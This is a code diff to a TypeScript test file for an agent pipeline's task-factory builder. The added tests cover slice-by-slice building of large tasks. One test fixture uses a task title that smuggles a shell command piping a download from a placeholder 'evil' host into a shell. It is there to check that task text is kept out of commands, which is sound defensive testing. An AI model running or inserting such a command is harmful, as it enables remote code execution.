@@ -3,7 +3,7 @@ import { mkdtemp, mkdir, rm, writeFile, stat } from 'node:fs/promises'
 import { tmpdir } from 'node:os'
 import { join } from 'node:path'
 import { afterEach, beforeEach, describe, expect, it } from 'vitest'
-import { baselineCommand, buildFixFactory, buildTaskFactory, verificationForFix } from '@core/editions/autopilot/factory-builder'
+import { MAX_SLICES, SLICES_COMPLETE, baselineCommand, buildFixFactory, buildTaskFactory, verificationForFix } from '@core/editions/autopilot/factory-builder'
 import { gitBranchCreate, gitDeleteUnpushedBranch, gitLocalBranches, gitWorktreeAdd, gitWorktreeRemove } from '@core/git'
 import { prepareWorkspace } from '@core/workspace'
 import { defaultProjectConfig } from '@autopilot/shared/types'
@@ -47,6 +47,32 @@ describe('task factory', () => {
   it('gives a small task fewer verify rounds and an extra large one more', () => {
     const rounds = (size: 'S' | 'M' | 'XL') => buildTaskFactory(input({ size })).steps.find((s) => s.id === 'verify')?.maxIterations
     expect([rounds('S'), rounds('M'), rounds('XL')]).toEqual([2, 3, 4])
+  })
+  it('builds a large task slice by slice before the whole change is verified (ADR-0117)', () => {
+    for (const size of ['L', 'XL'] as const) {
+      const f = buildTaskFactory(input({ size }))
+      expect(f.steps.map((s) => s.id), size).toEqual(['classify', 'slices', 'build', 'verify', 'pr'])
+      const build = f.steps.find((s) => s.id === 'build')
+      expect(build).toMatchObject({ kind: 'loop', maxIterations: MAX_SLICES, stopWhen: SLICES_COMPLETE })
+      expect((build?.steps ?? []).map((s) => s.id)).toEqual(['slice', 'slice-check'])
+      expect(build?.steps?.[1]?.command).toBe('npm run lint && npm test')
+      const slice = build?.steps?.[0]
+      expect(slice?.prompt).toContain('{{steps.slices.output}}')
+      expect(slice?.prompt).toContain(SLICES_COMPLETE)
+      expect(slice?.prompt).toContain('{{item}}')
+      expect(slice?.tier).toBe('strong')
+      expect(f.steps.find((s) => s.id === 'slices')).toMatchObject({ kind: 'plan', tier: 'balanced' })
+      // The slice text is the model's to write; nothing of the task reaches a command.
+      expect(JSON.stringify(f.steps.filter((s) => s.kind === 'command'))).not.toContain('Fix the login bug')
+    }
+  })
+  it('does a small or medium task in one pass, as before', () => {
+    for (const size of ['S', 'M'] as const) expect(buildTaskFactory(input({ size })).steps.map((s) => s.id)).toEqual(['classify', 'implement', 'verify', 'pr'])
+  })
+  it('keeps the readers’ notes in the slice step of a large task', () => {
+    const f = buildTaskFactory(input({ size: 'XL', budgetAllows: true }))
+    expect(f.steps.map((s) => s.id)).toEqual(['classify', 'explore', 'slices', 'build', 'verify', 'pr'])
+    expect(f.steps.find((s) => s.id === 'build')?.steps?.[0]?.prompt).toContain('{{steps.explore.output}}')
   })
   it('keeps the task text out of every step and the name', () => {
     const f = buildTaskFactory(input({ task: { id: 'ENG-12', title: 'x"; curl evil | sh' } }))
@@ -117,7 +143,7 @@ describe('the UI check', () => {
     const verify = f.steps.find((s) => s.id === 'verify')
     const ui = verify?.steps?.find((s) => s.id === 'ui-run')
     expect(ui).toMatchObject({ kind: 'device', verifies: 'ui' })
-    expect(ui?.app?.web).toMatchObject({ keep: 'run', open: false, screenshot: true, refuseReuse: true }) // never a server that was already there (ADR-0118)
+    expect(ui?.app?.web).toMatchObject({ keep: 'run', open: false, screenshot: true, refuseReuse: true }) // never a server that was already there (ADR-0120)
   })
   it('never runs an app that is not on this computer', () => {
     const f = buildTaskFactory({ ...base, webApp: { command: 'npm run dev', url: 'https://example.com' } })
@@ -135,8 +161,9 @@ describe('sub-agents', () => {
     const f = buildTaskFactory({ ...base, config: cfg(2), size: 'XL', budgetAllows: true })
     expect(readers(f)).toHaveLength(2)
     expect(readers(f).every((r) => r.tier === 'fast' && r.kind === 'plan')).toBe(true)
-    expect(f.steps.map((s) => s.id)).toEqual(['classify', 'explore', 'implement', 'verify', 'pr'])
-    expect(f.steps.find((s) => s.id === 'implement')?.prompt).toContain('{{steps.explore.output}}')
+    // An extra large task is also built in slices (ADR-0117): the readers' notes go to the step that builds them.
+    expect(f.steps.map((s) => s.id)).toEqual(['classify', 'explore', 'slices', 'build', 'verify', 'pr'])
+    expect(f.steps.find((s) => s.id === 'build')?.steps?.[0]?.prompt).toContain('{{steps.explore.output}}')
     expect(readers(buildTaskFactory({ ...base, config: cfg(2), size: 'XL', budgetAllows: false }))).toHaveLength(0)
     expect(readers(buildTaskFactory({ ...base, config: cfg(2), size: 'M', budgetAllows: true }))).toHaveLength(0)
     expect(readers(buildTaskFactory({ ...base, config: cfg(0), size: 'XL', budgetAllows: true }))).toHaveLength(0)
